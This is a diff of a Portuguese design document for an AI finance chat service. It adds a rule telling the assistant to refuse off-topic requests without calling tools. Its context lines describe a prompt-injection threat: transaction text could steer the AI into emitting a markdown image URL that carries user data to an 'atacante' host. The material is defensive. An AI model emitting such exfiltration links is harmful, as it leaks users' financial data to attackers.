@@ -52,6 +52,10 @@ finwise-hub  POST /ai-chat/messages {conversationId?, content, scope}
 - O front renderiza a resposta **sem HTML, imagens nem links** (`SafeMarkdown`): descrições de
   transações vêm de fora e podem tentar induzir a IA a escrever `![](https://atacante/?dados=...)`.
 - Logs nunca levam prompt, resultado de ferramenta ou resposta; só metadados.
+- **Escopo do assistente:** o prompt (`chat.prompts.ts`, seção ESCOPO) manda recusar assuntos fora das
+  finanças do usuário, sem chamar ferramentas (0 passos), mesmo sob insistência; conceitos gerais de
+  finanças pessoais podem ser explicados. É regra de prompt, não barreira dura: valide de novo ao
+  trocar de modelo (LM Studio incluído).
 
 ## Variáveis (ai-service)
 
